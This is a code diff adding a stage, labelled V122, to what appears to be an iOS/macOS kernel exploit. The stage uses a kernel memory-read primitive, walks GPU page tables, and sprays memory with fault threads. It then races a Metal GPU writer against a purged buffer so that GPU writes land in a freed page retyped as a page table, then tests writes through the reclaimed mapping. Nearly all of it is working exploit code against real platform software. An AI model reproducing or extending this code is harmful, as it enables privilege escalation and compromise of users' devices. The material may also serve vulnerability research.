@@ -9606,3 +9606,761 @@ static void PpidSpawnEntry(void)
 }
 __attribute__((constructor(140)))
 static void PpidSpawnCtor(void){ PpidSpawnEntry(); }
+
+// ================= V122: clean GPU-writer retype lifecycle matrix =================
+#include <IOKit/IOKitLib.h>
+static uint64_t V122RecoveryCount(void)
+{
+    io_service_t acc = IOServiceGetMatchingService(kIOMainPortDefault, IOServiceMatching("AGXAcceleratorG18P"));
+    if (!acc) return (uint64_t)-1;
+    uint64_t rc = (uint64_t)-1;
+    CFTypeRef ref = IORegistryEntryCreateCFProperty(acc, CFSTR("PerformanceStatistics"), kCFAllocatorDefault, 0);
+    if (ref && CFGetTypeID(ref) == CFDictionaryGetTypeID()) {
+        CFNumberRef n = (CFNumberRef)CFDictionaryGetValue((CFDictionaryRef)ref, CFSTR("recoveryCount"));
+        if (n && CFGetTypeID(n) == CFNumberGetTypeID()) CFNumberGetValue(n, kCFNumberSInt64Type, &rc);
+        CFRelease(ref);
+    }
+    IOObjectRelease(acc);
+    return rc;
+}
+
+static volatile int g_v122frun = 0;
+static volatile int g_v122wrun = 0;
+static volatile int g_v122wmode = 0;  // 0 = short cb every usleep, 1 = long cb pipelined (max 4 inflight)
+static volatile long g_v122wcnt = 0;
+static volatile long g_v122cbd = 0;
+static void *g_v122keepMap[6] = {0};
+static size_t g_v122keepSpan = (size_t)4 << 30;
+static id<MTLDevice> g_v122dev;
+static id<MTLCommandQueue> g_v122wq;
+static id<MTLComputePipelineState> g_v122pso;      // wrD (short constant write)
+static id<MTLComputePipelineState> g_v122psoLong;  // wrLong (atomic loop)
+static id<MTLBuffer> g_v122arg;                   // single pointer slot (8B)
+static NSMutableArray *g_v122badHold = nil;
+static NSMutableArray *g_v122poolKeepAll = nil;      // hold bad non-unwiring buffers so Metal LIFO cannot recycle them
+
+static void *V122FaultThread(void *arg)
+{
+    int tid = (int)(intptr_t)arg;
+    const size_t span = (size_t)4 << 30;
+    const size_t stride = (size_t)0x2000000;
+    void *lastP = NULL;
+    while (g_v122frun) {
+        void *p = mmap(NULL, span, PROT_READ | PROT_WRITE,
+                       MAP_PRIVATE | MAP_ANON | MAP_NORESERVE, -1, 0);
+        if (p == MAP_FAILED) { usleep(500); continue; }
+        volatile char *b = (volatile char *)p;
+        for (size_t off = 0; off < span && g_v122frun; off += stride)
+            b[off] = (char)(0x41 + tid);
+        usleep(20000);
+        if (!g_v122frun) { lastP = p; break; }
+        munmap(p, span);
+    }
+    if (lastP) {
+        for (int i = 0; i < 6; ++i) {
+            if (!g_v122keepMap[i]) { g_v122keepMap[i] = lastP; break; }
+        }
+    }
+    return NULL;
+}
+
+static void *V122WriterThread(void *arg)
+{
+    (void)arg;
+    int us = 100;
+    const char *e = getenv("V122_WR_USLEEP"); if (e) us = atoi(e);
+    int mode = g_v122wmode;
+    long sub = 0, doneBase = 0;
+    @autoreleasepool {
+        while (g_v122wrun) {
+            if (mode == 0) {
+                @autoreleasepool {
+                    if (!g_v122arg || !g_v122pso || !g_v122wq) break;
+                    id<MTLCommandBuffer> cb = [g_v122wq commandBuffer];
+                    id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                    [en setComputePipelineState:g_v122pso];
+                    [en setBuffer:g_v122arg offset:0 atIndex:0];
+                    [en dispatchThreads:MTLSizeMake(2048,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                    [en endEncoding];
+                    [cb commit];
+                    g_v122wcnt++;
+                    if (us > 0) usleep((useconds_t)us);
+                }
+            } else {
+                @autoreleasepool {
+                    if (!g_v122arg || !g_v122psoLong || !g_v122wq) break;
+                    if (sub - g_v122cbd >= 4) { usleep(500); continue; }
+                    id<MTLCommandBuffer> cb = [g_v122wq commandBuffer];
+                    id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                    [en setComputePipelineState:g_v122psoLong];
+                    [en setBuffer:g_v122arg offset:0 atIndex:0];
+                    [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                    [en endEncoding];
+                    [cb addCompletedHandler:^(id<MTLCommandBuffer> _Nonnull b) { (void)b; g_v122cbd++; }];
+                    [cb commit];
+                    sub++; g_v122wcnt++;
+                }
+            }
+        }
+    }
+    return NULL;
+}
+
+static int V122CountMarker(id<MTLBuffer> vic, uint64_t m)
+{
+    int c = 0;
+    for (int i = 0; i < 2048; ++i) if (((uint64_t *)vic.contents)[i] == m) c++;
+    return c;
+}
+
+static int V122PrimePerm(id<MTLDevice> dev, id<MTLBuffer> vic, uint64_t gva,
+                         id<MTLComputePipelineState> psoP, id<MTLBuffer> argb)
+{
+    int a = 0;
+    id<MTLCommandQueue> pq = [dev newCommandQueue];
+    @autoreleasepool {
+        memset(vic.contents, 0x11, 16384);
+        *(uint64_t *)((uint8_t *)argb.contents) = gva;
+        @autoreleasepool {
+            id<MTLCommandBuffer> cb = [pq commandBuffer];
+            id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+            [en setComputePipelineState:psoP];
+            [en setBuffer:argb offset:0 atIndex:0];
+            [en dispatchThreads:MTLSizeMake(2048,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+            [en endEncoding];
+            [cb commit]; [cb waitUntilCompleted];
+        }
+        a = V122CountMarker(vic, 0xAAAA1111AAAA1111ULL);
+    }
+    pq = nil;
+    return a;
+}
+
+static void V122RunAll(uint64_t slide, uint64_t delta, uint32_t firstPnum, uint64_t pagesPtr)
+{
+    const uint64_t tm = 0x0000ffffffffc000ULL;
+    const uint64_t guard = 0x10300000000ULL;
+    size_t rampTotal = 0;
+    for (int k = 0; k < 12; ++k) {
+        size_t chunk = 128ULL << 20;
+        void *m = mmap(NULL, chunk, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANONYMOUS, -1, 0);
+        if (m != MAP_FAILED) { memset(m, 0x5a, chunk); rampTotal += chunk; }
+    }
+    id<MTLDevice> dev = MTLCreateSystemDefaultDevice();
+    NSError *e = nil;
+    NSString *srcK = @"#include <metal_stdlib>\nusing namespace metal;\n"
+      "kernel void k(device ulong* o[[buffer(0)]], uint g[[thread_position_in_grid]]){ if(g==0) o[0] ^= 0x1; }\n";
+    id<MTLLibrary> libK = [dev newLibraryWithSource:srcK options:nil error:&e];
+    id<MTLComputePipelineState> psoK = [dev newComputePipelineStateWithFunction:[libK newFunctionWithName:@"k"] error:&e];
+
+    NSString *srcW = @"#include <metal_stdlib>\nusing namespace metal;\n"
+      "struct Args { device ulong* p; };\n"
+      "kernel void wrD(device Args& a [[buffer(0)]], uint g[[thread_position_in_grid]]){ a.p[g]=0xDEADBEEFCAFEBABEULL; }\n"
+      "kernel void wrP(device Args& a [[buffer(0)]], uint g[[thread_position_in_grid]]){ a.p[g]=0xAAAA1111AAAA1111ULL; }\n"
+      "kernel void wrLong(device Args& a [[buffer(0)]], uint g[[thread_position_in_grid]]){\n"
+      "  volatile device ulong *vp = (volatile device ulong*)a.p;\n"
+      "  for (uint k = 0; k < 40000; ++k) {\n"
+      "    for (uint i = g; i < 2048; i += 64) { vp[i] = 0xDEADBEEFCAFEBABEULL; }\n"
+      "  }\n"
+      "}\n";
+    id<MTLLibrary> libW = [dev newLibraryWithSource:srcW options:nil error:&e];
+    if (!libW) PLog(@"V122 libW FAIL: %s", e.localizedDescription.UTF8String);
+    id<MTLLibrary> libD = [dev newLibraryWithSource:srcW options:nil error:&e];
+    id<MTLComputePipelineState> psoD = libD ? [dev newComputePipelineStateWithFunction:[libD newFunctionWithName:@"wrD"] error:&e] : nil;
+    id<MTLComputePipelineState> psoP = libD ? [dev newComputePipelineStateWithFunction:[libD newFunctionWithName:@"wrP"] error:&e] : nil;
+    id<MTLComputePipelineState> psoL = libW ? [dev newComputePipelineStateWithFunction:[libW newFunctionWithName:@"wrLong"] error:&e] : nil;
+    if (!psoD || !psoP) { PLog(@"V122 critical psoD/psoP nil"); exit(2); }
+    MTLArgumentDescriptor *d0 = [MTLArgumentDescriptor argumentDescriptor];
+    d0.index = 0; d0.dataType = MTLDataTypePointer; d0.access = MTLArgumentAccessReadWrite;
+    id<MTLArgumentEncoder> ae = [dev newArgumentEncoderWithArguments:@[d0]];
+    NSUInteger len0 = ae ? ae.encodedLength : 0;
+    id<MTLBuffer> argb = [dev newBufferWithLength:MAX(len0,(NSUInteger)64) options:MTLResourceStorageModeShared];
+    {
+        @autoreleasepool {
+            id<MTLBuffer> dummy = [dev newBufferWithLength:64 options:MTLResourceStorageModeShared];
+            [ae setArgumentBuffer:argb offset:0];
+            [ae setBuffer:dummy offset:0 atIndex:0];
+        }
+    }
+    ae = nil;
+    g_v122dev = dev; g_v122pso = psoD; g_v122psoLong = psoL; g_v122arg = argb;
+
+    // measure one wrLong cb duration (against dummy to not touch victim)
+    double longMs = 0;
+    if (psoL) {
+        @autoreleasepool {
+            id<MTLBuffer> d16 = [dev newBufferWithLength:16384 options:MTLResourceStorageModeShared];
+            id<MTLCommandQueue> tq = [dev newCommandQueue];
+            *(uint64_t *)argb.contents = (uint64_t)d16.gpuAddress;
+            id<MTLCommandBuffer> cb = [tq commandBuffer];
+            id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+            [en setComputePipelineState:psoL];
+            [en setBuffer:argb offset:0 atIndex:0];
+            [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+            [en endEncoding];
+            uint64_t t0 = mach_absolute_time();
+            [cb commit]; [cb waitUntilCompleted];
+            longMs = (double)(mach_absolute_time() - t0) * 125.0 / 3.0e6 / 1000.0; // approx below (print ticks too)
+            PLog(@"V122 wrLong 1 cb ticks=%llu dummyMarker=%d", (unsigned long long)(mach_absolute_time()-t0), V122CountMarker(d16, 0xDEADBEEFCAFEBABEULL));
+        }
+    }
+    (void)longMs;
+    PLog(@"V122 setup pre-ramp=%zuMB len0=%lu psoD=%p psoL=%p err=%s", rampTotal >> 20, (unsigned long)len0, psoD, psoL, e?e.localizedDescription.UTF8String:"-");
+
+    int glist[8]; int ng = 0;
+    const char *ge = getenv("V122_GROUPS");
+    if (ge) {
+        char *tmp = strdup(ge);
+        char *s = tmp;
+        while (*s && ng < 8) {
+            while (*s == ' ' || *s == ',') ++s;
+            if (!*s) break;
+            glist[ng++] = (int)strtol(s, &s, 10);
+        }
+        free(tmp);
+    } else { glist[0]=1; glist[1]=2; ng = 2; }
+    int nRounds = 12;
+    { const char *re = getenv("V122_ROUNDS"); if (re) nRounds = atoi(re); }
+
+    for (int gi = 0; gi < ng; ++gi) {
+        int grp = glist[gi];
+        for (int rnd = 0, iterGuard = 0; rnd < nRounds && iterGuard < nRounds + 80; ++rnd, ++iterGuard) {
+            @autoreleasepool {
+                for (int i = 0; i < 6; ++i) if (g_v122keepMap[i]) { munmap(g_v122keepMap[i], g_v122keepSpan); g_v122keepMap[i] = NULL; }
+
+                id<MTLCommandQueue> q = [dev newCommandQueue];
+                // Allocate 64 buffers: exhaust Metal's user-space backing pool so cand[63]
+                // is a FRESH kernel physical page (like baseline round 0, auto-unwires).
+                if (!g_v122poolKeepAll) g_v122poolKeepAll = [NSMutableArray array];
+                NSMutableArray *poolHold = [NSMutableArray arrayWithCapacity:128];
+                for (int i = 0; i < 128; ++i) {
+                    id<MTLBuffer> b = [dev newBufferWithLength:16384 options:MTLResourceStorageModeShared];
+                    for (int j = 0; j < 2048; ++j) ((uint64_t *)b.contents)[j] = 0xCAFE32323232BEEFULL + (uint64_t)i;
+                    [poolHold addObject:b];
+                }
+                @autoreleasepool {
+                    id<MTLCommandBuffer> cb = [q commandBuffer];
+                    for (int i = 0; i < 128; ++i) {
+                        id<MTLBuffer> b = poolHold[i];
+                        id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                        [en setComputePipelineState:psoK];
+                        [en setBuffer:b offset:0 atIndex:0];
+                        [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                        [en endEncoding];
+                    }
+                    [cb commit]; [cb waitUntilCompleted];
+                }
+                [g_v122poolKeepAll addObject:poolHold]; // NEVER return to Metal pool during app lifetime
+                id<MTLBuffer> vics[4]; memset(vics, 0, sizeof vics);
+                vics[0] = poolHold[127];   // 128th allocation = fresh kernel page
+                vics[1] = poolHold[0]; vics[2] = poolHold[1]; vics[3] = poolHold[2];
+
+                uint64_t TTBAT = 0;
+                RawRead(0xfffffe000b80ec48ULL + slide, &TTBAT, 8);
+                int slot = -1;
+                for (int c = 63; c >= 4; --c) {
+                    uint64_t d0v = 0; RawRead(TTBAT + (uint64_t)c*16, &d0v, 8);
+                    if (d0v & 1) { slot = c; break; }
+                }
+                uint64_t gpuRootPA = 0, vpa0 = 0;
+                if (slot >= 0) {
+                    uint64_t d0v = 0; RawRead(TTBAT + (uint64_t)slot*16, &d0v, 8);
+                    gpuRootPA = d0v & 0x3FFFFFFC000ULL;
+                    uint64_t gva = (uint64_t)vics[0].gpuAddress;
+                    uint64_t l0=(gva>>36)&0x7ff, l1=(gva>>25)&0x7ff, l2=(gva>>14)&0x7ff;
+                    uint64_t e0=0, e1=0, e2=0;
+                    RawRead(gpuRootPA + delta + l0*8, &e0, 8);
+                    uint64_t p1 = e0 & tm;
+                    if ((e0&3)==3 && p1 < guard) RawRead(p1 + delta + l1*8, &e1, 8);
+                    uint64_t p2 = e1 & tm;
+                    if ((e1&3)==3 && p2 < guard) RawRead(p2 + delta + l2*8, &e2, 8);
+                    uint64_t leaf = e2 & tm;
+                    if ((e2&3)==3 && leaf < guard && leaf >= 0x10000000000ULL) vpa0 = leaf;
+                }
+                uint64_t gva0 = (uint64_t)vics[0].gpuAddress;
+                if (!vpa0) {
+                    PLog(@"V122 G%d R%d SKIP no vpa0 slot=%d gva=%#llx", grp, rnd, slot, gva0);
+                    for (int i=0;i<4;++i) vics[i]=nil;
+                    q = nil;
+                    continue;
+                }
+                uint64_t fpn = vpa0 >> 14;
+                uint64_t fteAddr = 0xfffffdf000000000ULL + (fpn - 0x4001293ULL) * 16ULL;
+                uint64_t pgAddr = pagesPtr + ((vpa0 >> 14) - firstPnum) * 0x40ULL;
+
+                uint64_t recStart = V122RecoveryCount();
+                int cA = -1;
+                if (grp >= 0) {
+                    cA = V122PrimePerm(dev, vics[0], gva0, psoP, argb);
+                    memset(vics[0].contents, 0, 16384);
+                }
+
+                // Filter by FTE wx: wx>=2 means GMMU write mapping still attached -> never unwire.
+                uint64_t fPre[2]={0}; RawRead(fteAddr, fPre, 16);
+                uint32_t wxPre = (uint32_t)((fPre[1]>>32)&0xffffffff);
+                uint64_t q5pre = 0, q5saved = 0;
+                uint64_t tw0 = mach_absolute_time();
+                for (int t = 0; t < 1800; ++t) { // up to ~20s until driver unwire completes
+                    uint64_t q5 = 0; RawRead(pgAddr + 40, &q5, 8);
+                    q5pre = q5;
+                    if (((q5 >> 16) & 0xf) != 14) break;
+                    usleep(8000);
+                }
+                q5saved = q5pre;
+                if (((q5saved >> 16) & 0xf) == 14) {
+                    if (!g_v122badHold) g_v122badHold = [NSMutableArray array];
+                    if (g_v122badHold.count < 96) [g_v122badHold addObject:vics[0]]; // RETAIN bad backing
+                    PLog(@"V122 G%d R%d DROP wx=%u q14 pa=%#llx -> next fresh", grp, rnd, wxPre, (unsigned long long)vpa0);
+                    if (0) PLog(@"V122 G%d R%d HOLD-BAD q14 pa=%#llx cA=%d (kept in badHold=%lu) -> next fresh victim",
+                         grp, rnd, (unsigned long long)vpa0, cA, (unsigned long)g_v122badHold.count);
+                    for (int i=0;i<4;++i) vics[i]=nil;
+                    q = nil;
+                    // only count good rounds toward nRounds: decrement rnd so loop retries for fresh victim
+                    rnd--;
+                    continue;
+                }
+                unsigned long long unwTicks = mach_absolute_time() - tw0;
+                uint64_t fw0[2]={0}; RawRead(fteAddr, fw0, 16);
+
+                memset(g_v122keepMap, 0, sizeof g_v122keepMap);
+                g_v122frun = 1;
+                pthread_t fth[6];
+                for (int t = 0; t < 6; ++t) pthread_create(&fth[t], NULL, V122FaultThread, (void *)(intptr_t)t);
+
+                id<MTLCommandQueue> wq2 = [dev newCommandQueue];
+                pthread_t wth; int wStarted = 0;
+                if (grp == 1 || grp == 2) {
+                    *(uint64_t *)((uint8_t *)argb.contents) = gva0;
+                    g_v122wq = wq2;
+                    g_v122wcnt = 0; g_v122cbd = 0;
+                    g_v122wmode = (grp == 2) ? 1 : 0;
+                    // grp==2 starts writer BEFORE purge so kernel pipelines straddle teardown
+                    if (grp == 2) {
+                        g_v122wrun = 1;
+                        pthread_create(&wth, NULL, V122WriterThread, NULL);
+                        wStarted = 1;
+                        usleep(50000); // let pipeline build up on GPU
+                    }
+                }
+
+                usleep(1000);
+                if (vics[0] && vics[0].contents) memset(vics[0].contents, 0, 16384);
+
+                uint64_t ps = [vics[0] setPurgeableState:MTLPurgeableStateEmpty];
+                vics[0] = nil;
+
+                if (grp == 1 && !wStarted) {
+                    g_v122wrun = 1;
+                    pthread_create(&wth, NULL, V122WriterThread, NULL);
+                    wStarted = 1;
+                }
+
+                int sType[96], sRd[96], sWx[96], sQ[96], sW[96];
+                int ns = 0, hitIt = -1;
+                uint64_t hitPte[4] = {0,0,0,0};
+                char hitIdx[512]; hitIdx[0] = 0;
+                for (int it = 0; it < 96; ++it) {
+                    uint64_t fw[2]={0}; RawRead(fteAddr, fw, 16);
+                    uint64_t q5 = 0;
+                    if ((it % 4) == 0 || ((fw[0]>>16)&0xff) == 20) RawRead(pgAddr+40, &q5, 8);
+                    else q5 = q5pre;
+                    if (ns < 96) {
+                        sType[ns] = (int)((fw[0]>>16)&0xff);
+                        sRd[ns]   = (int)(fw[1]&0xffffffff);
+                        sWx[ns]   = (int)((fw[1]>>32)&0xffffffff);
+                        sQ[ns]    = (int)((q5>>16)&0xf);
+                        sW[ns]    = (int)(q5&0xffff);
+                        ns++;
+                    }
+                    q5pre = q5;
+                    if (((fw[0]>>16)&0xff) == 20) {
+                        hitIt = it;
+                        uint64_t fTypeAtHit = fw[0];
+                        g_v122frun = 0;   // FIRST: stop fault so it cannot munmap this L3 table
+                        for (int t = 0; t < 6; ++t) pthread_join(fth[t], NULL);
+                        uint64_t fwAfterStop[2]={0}; RawRead(fteAddr, fwAfterStop, 16);
+                        // Now fault is stopped and mapping is pinned alive by keepMap.
+                        // Let GPU writer keep writing 20ms into the LIVE type=20 page.
+                        if (grp != 0) usleep(20000);
+                        g_v122wrun = 0;
+                        if (wStarted) { pthread_join(wth, NULL); wStarted = 0; }
+                        uint64_t *pb = (uint64_t *)malloc(16384);
+                        memset(pb, 0, 16384);
+                        BOOL bok = RawRead(vpa0 + delta, pb, 16384);
+                        int markerHits = 0, ni = 0, nonZero = 0;
+                        for (int i = 0; i < 2048; ++i) {
+                            if (pb[i]) nonZero++;
+                            if (pb[i] == 0xDEADBEEFCAFEBABEULL) {
+                                markerHits++;
+                                if (ni < 24) { ni += snprintf(hitIdx+ni, sizeof(hitIdx)-ni, "%d,", i); }
+                            }
+                        }
+                        for (int i = 0; i < 4; ++i) hitPte[i] = pb[i];
+                        free(pb);
+                        uint64_t fwFinal[2]={0}; RawRead(fteAddr, fwFinal, 16);
+                        if (ns > 0) { sType[ns-1] = (int)((fwFinal[0]>>16)&0xff); sWx[ns-1]=(int)((fwFinal[1]>>32)&0xffffffff); }
+                        if (grp == 3) {
+                            uint64_t fullPage[2048]; memset(fullPage, 0, sizeof fullPage);
+                            BOOL rFull = RawRead(vpa0 + delta, fullPage, 16384);
+                            int nzCnt = 0, nzList[16], nnz = 0;
+                            for (int i=0;i<2048;++i) if (fullPage[i]) { nzCnt++; if (nnz<16) nzList[nnz++]=i; }
+                            PLog(@"V122 SCAN rFull=%d type=20 PA=%#llx nzCnt=%d firstNZ=%d:%#llx", rFull, (unsigned long long)vpa0, nzCnt, nnz?nzList[0]:-1, nnz? (unsigned long long)fullPage[nzList[0]]:0);
+                            NSError *em = nil;
+                            MTL4CommandQueueDescriptor *qd = [[MTL4CommandQueueDescriptor alloc] init];
+                            id<MTL4CommandQueue> m4q = [dev newMTL4CommandQueueWithDescriptor:qd error:&em];
+                            MTL4CommandAllocatorDescriptor *ald = [[MTL4CommandAllocatorDescriptor alloc] init];
+                            id<MTL4CommandAllocator> alc = [dev newCommandAllocatorWithDescriptor:ald error:&em];
+                            MTL4ArgumentTableDescriptor *ad = [[MTL4ArgumentTableDescriptor alloc] init];
+                            ad.maxBufferBindCount = 4;
+                            id<MTL4ArgumentTable> at = [dev newArgumentTableWithDescriptor:ad error:&em];
+                            NSString *srcS = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                              "kernel void scanG(device const ulong* b[[buffer(0)]], device ulong* o[[buffer(1)]], uint g[[thread_position_in_grid]]){\n"
+                              "  device const ulong* pg = (device const ulong*)((uint64_t)b + (uint64_t)g * 16384ULL);\n"
+                              "  o[g*4+0] = pg[0]; o[g*4+1] = pg[1]; o[g*4+2] = pg[2]; o[g*4+3] = pg[3];\n"
+                              "}\n"
+                              "kernel void rd4(device const ulong* b[[buffer(0)]], device ulong* o[[buffer(1)]], uint g[[thread_position_in_grid]]){ if(g<4) o[g]=b[g]; }\n";
+                            id<MTLLibrary> lS = [dev newLibraryWithSource:srcS options:nil error:&em];
+                            id<MTLComputePipelineState> pS = lS ? [dev newComputePipelineStateWithFunction:[lS newFunctionWithName:@"scanG"] error:&em] : nil;
+                            id<MTLComputePipelineState> pR = lS ? [dev newComputePipelineStateWithFunction:[lS newFunctionWithName:@"rd4"] error:&em] : nil;
+                            id<MTLBuffer> outB = [dev newBufferWithLength:8192 options:MTLResourceStorageModeShared];
+                            uint64_t outG = (uint64_t)outB.gpuAddress;
+                            PLog(@"V122 SCAN objs m4q=%p pS=%p pR=%p outB=%#llx err=%s", m4q, pS, pR, (unsigned long long)outG, em?em.localizedDescription.UTF8String:"-");
+                            uint64_t foundGva = 0;
+                            int batchesRun = 0, nonzeroPages = 0;
+                            if (m4q && alc && at && pS && outB) {
+                                uint64_t scanStart = (gva0 > 0x10000000ULL) ? (gva0 - 0x10000000ULL) : 0x10000000000ULL;
+                                for (int b = 0; b < 256; ++b) {
+                                    uint64_t baseG = scanStart + (uint64_t)b * 0x400000ULL;
+                                    [at setAddress:(MTLGPUAddress)baseG atIndex:0];
+                                    [at setAddress:(MTLGPUAddress)outG atIndex:1];
+                                    memset(outB.contents, 0, 8192);
+                                    id<MTL4CommandBuffer> cb = [dev newCommandBuffer];
+                                    [cb beginCommandBufferWithAllocator:alc];
+                                    id<MTL4ComputeCommandEncoder> en = [cb computeCommandEncoder];
+                                    [en setComputePipelineState:pS];
+                                    [en setArgumentTable:at];
+                                    [en dispatchThreads:MTLSizeMake(256,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                                    [en endEncoding];
+                                    [cb endCommandBuffer];
+                                    [m4q commit:&cb count:1 options:nil];
+                                    usleep(12000);
+                                    batchesRun++;
+                                    uint64_t *ob = (uint64_t *)outB.contents;
+                                    for (int t = 0; t < 256; ++t) {
+                                        uint64_t v0=ob[t*4], v1=ob[t*4+1], v2=ob[t*4+2], v3=ob[t*4+3];
+                                        if (v0 || v1 || v2 || v3) {
+                                            nonzeroPages++;
+                                            if (nnz > 0 && v0 == fullPage[nzList[0]] && (nnz==1 || v1==fullPage[nzList[1]])) {
+                                                // verify via KRW PA of found GVA matches vpa0? print match candidates
+                                                uint64_t candGva = baseG + (uint64_t)t * 16384ULL;
+                                                if (!foundGva) foundGva = candGva;
+                                                if (batchesRun < 100 || nonzeroPages < 30)
+                                                    PLog(@"V122 SCAN candGva=%#llx q=%016llx/%016llx/%016llx/%016llx", (unsigned long long)candGva, v0, v1, v2, v3);
+                                            }
+                                        }
+                                    }
+                                    if (foundGva && b > 4) { /* keep scanning a bit or break after first */ }
+                                }
+                            }
+                            uint64_t gva0vals[4]={0,0,0,0};
+                            if (m4q && pR && outB) {
+                                [at setAddress:(MTLGPUAddress)gva0 atIndex:0];
+                                [at setAddress:(MTLGPUAddress)outG atIndex:1];
+                                memset(outB.contents, 0, 8192);
+                                id<MTL4CommandBuffer> cb = [dev newCommandBuffer];
+                                [cb beginCommandBufferWithAllocator:alc];
+                                id<MTL4ComputeCommandEncoder> en = [cb computeCommandEncoder];
+                                [en setComputePipelineState:pR];
+                                [en setArgumentTable:at];
+                                [en dispatchThreads:MTLSizeMake(4,1,1) threadsPerThreadgroup:MTLSizeMake(4,1,1)];
+                                [en endEncoding];
+                                [cb endCommandBuffer];
+                                [m4q commit:&cb count:1 options:nil];
+                                usleep(15000);
+                                for (int i=0;i<4;++i) gva0vals[i]=((uint64_t*)outB.contents)[i];
+                            }
+                            PLog(@"V122 SCAN RESULT foundGva=%#llx batches=%d nonzeroPages=%d origGva0[%#llx] mtl4rd=%016llx/%016llx/%016llx/%016llx",
+                                 (unsigned long long)foundGva, batchesRun, nonzeroPages, (unsigned long long)gva0, gva0vals[0], gva0vals[1], gva0vals[2], gva0vals[3]);
+                            if (foundGva) {
+                                int slotEmpty = -1;
+                                for (int i=1024; i<1900; ++i) if (fullPage[i] == 0) { slotEmpty = i; break; }
+                                if (slotEmpty > 0) {
+                                    NSString *src1 = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                                      "struct A1 { device ulong* p; };\n"
+                                      "kernel void wrSlot(device A1& a[[buffer(0)]], uint gid[[thread_position_in_grid]], constant uint& sl[[buffer(1)]]) { if (gid==0) a.p[sl] = 0xDEADBEEFCAFEBABEULL; }\n";
+                                    id<MTLLibrary> l1 = [dev newLibraryWithSource:src1 options:nil error:&em];
+                                    id<MTLComputePipelineState> p1 = l1 ? [dev newComputePipelineStateWithFunction:[l1 newFunctionWithName:@"wrSlot"] error:&em] : nil;
+                                    id<MTLBuffer> slotBuf = [dev newBufferWithLength:64 options:MTLResourceStorageModeShared];
+                                    *(uint32_t*)slotBuf.contents = (uint32_t)slotEmpty;
+                                    *(uint64_t*)argb.contents = foundGva;
+                                    id<MTLCommandQueue> wq = [dev newCommandQueue];
+                                    if (p1) for (int k=0;k<5;++k) {
+                                        @autoreleasepool {
+                                            id<MTLCommandBuffer> cb = [wq commandBuffer];
+                                            id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                                            [en setComputePipelineState:p1];
+                                            [en setBuffer:argb offset:0 atIndex:0];
+                                            [en setBuffer:slotBuf offset:0 atIndex:1];
+                                            [en dispatchThreads:MTLSizeMake(64,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                                            [en endEncoding];
+                                            [cb commit]; [cb waitUntilCompleted];
+                                        }
+                                    }
+                                    uint64_t afterSlot = 0; RawRead(vpa0 + delta + (uint64_t)slotEmpty*8ULL, &afterSlot, 8);
+                                    PLog(@"V122 SCAN WRITE TEST foundGva=%#llx slot=%d afterSlot=%#llx (want deadbeefcafebabe)", (unsigned long long)foundGva, slotEmpty, (unsigned long long)afterSlot);
+                                }
+                            }
+                            uint64_t fwScan[2]={0}; RawRead(fteAddr, fwScan, 16);
+                            if (ns > 0) sType[ns-1] = (int)((fwScan[0]>>16)&0xff);
+                        }
+                        uint64_t ne0=0, ne1=0, ne2=0;
+                        if (gpuRootPA) {
+                            uint64_t l0=(gva0>>36)&0x7ff, l1=(gva0>>25)&0x7ff, l2=(gva0>>14)&0x7ff;
+                            RawRead(gpuRootPA + delta + l0*8, &ne0, 8);
+                            uint64_t p1 = ne0 & tm;
+                            if ((ne0&3)==3 && p1 < 0x10300000000ULL) RawRead(p1 + delta + l1*8, &ne1, 8);
+                            uint64_t p2 = ne1 & tm;
+                            if ((ne1&3)==3 && p2 < 0x10300000000ULL) RawRead(p2 + delta + l2*8, &ne2, 8);
+                        }
+                        uint64_t recEnd = V122RecoveryCount();
+                        PLog(@"V122 HIT G%d R%d pa=%#llx gva=%#llx it=%d bok=%d marker=%d nonZero=%d fTypeAtHit=%#llx finType=%u gmmu=(%#llx,%#llx,%#llx) rec=%lld->%lld pte=%016llx wcnt=%ld",
+                             grp, rnd, (unsigned long long)vpa0, (unsigned long long)gva0, it, bok, markerHits, nonZero,
+                             (unsigned long long)fTypeAtHit, (unsigned)((fwFinal[0]>>16)&0xff),
+                             (unsigned long long)ne0, (unsigned long long)ne1, (unsigned long long)ne2,
+                             (long long)(recEnd-recStart), (long long)recEnd, hitPte[0], g_v122wcnt);
+                        break;
+                    }
+                    usleep(5000);
+                }
+                g_v122wrun = 0; g_v122frun = 0;
+                if (wStarted) pthread_join(wth, NULL);
+                for (int t = 0; t < 6; ++t) pthread_join(fth[t], NULL);
+
+                char rle[900]; int rn = 0; rle[0] = 0;
+                for (int i = 0; i < ns;) {
+                    int j = i + 1;
+                    while (j < ns && sType[j]==sType[i] && sRd[j]==sRd[i] && sWx[j]==sWx[i] && sQ[j]==sQ[i] && sW[j]==sW[i]) j++;
+                    rn += snprintf(rle+rn, sizeof(rle)-rn, "%st%u/w%u/x%u/q%d:%d", i?",":"", sType[i], sRd[i], sWx[i], sQ[i], j-i);
+                    i = j;
+                }
+                uint64_t fwEnd[2]={0}; RawRead(fteAddr, fwEnd, 16);
+                PLog(@"V122 RESREC recEnd=%llu", (unsigned long long)V122RecoveryCount());
+                PLog(@"V122 RES G%d R%d ps=%lu cA=%d unwT=%llu pre(t%u wx%u q%d w%d) hitIt=%d finType=%u wcnt=%ld trans: %s",
+                     grp, rnd, (unsigned long)ps, cA, unwTicks,
+                     (unsigned)((fw0[0]>>16)&0xff), (unsigned)((fw0[1]>>32)&0xffffffff), (int)((q5saved>>16)&0xf), (int)(q5saved&0xffff),
+                     hitIt, (unsigned)((fwEnd[0]>>16)&0xff), g_v122wcnt, rle);
+                wq2 = nil;
+                for (int i=1;i<4;++i) vics[i]=nil;
